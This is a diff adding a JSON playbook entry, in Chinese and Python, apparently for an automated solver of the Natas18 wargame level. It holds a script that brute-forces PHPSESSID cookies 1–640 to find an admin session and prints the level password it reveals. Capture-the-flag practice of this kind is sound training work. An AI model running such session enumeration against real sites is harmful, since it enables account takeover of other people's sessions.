@@ -1,0 +1,7 @@
+{
+  "id": "natas-session-brute-exec",
+  "title": "Natas18 会话爆破：maxid=640，PHPSESSID 1..640 找 admin",
+  "purpose": "natas18 的登录校验被禁用，session id 由 rand(1,640) 生成；直接遍历 PHPSESSID 找 admin 会话。",
+  "code": "# NATAS_SESSION_BRUTE_EXEC: maxid=640，暴力 PHPSESSID 找 admin 会话\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nMAXID = __MAXID__\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\nfor sid in range(1, MAXID + 1):\n    resp = session.get(BASE + \"index.php\",\n                       cookies={\"PHPSESSID\": str(sid)}, timeout=10)\n    if \"You are an admin\" in resp.text:\n        print(\"SID\", sid, flush=True)\n        matches = re.findall(r\"[A-Za-z0-9]{32}\", resp.text)\n        print(\"RESULT:\", matches, flush=True)\n        print(resp.text, flush=True)\n        break\nelse:\n    print(\"NO_ADMIN_SESSION\", flush=True)\n",
+  "note": "只对 natas18 模式、源码出现 maxid/PHPSESSID 的页面执行一次；maxid 默认 640。"
+}
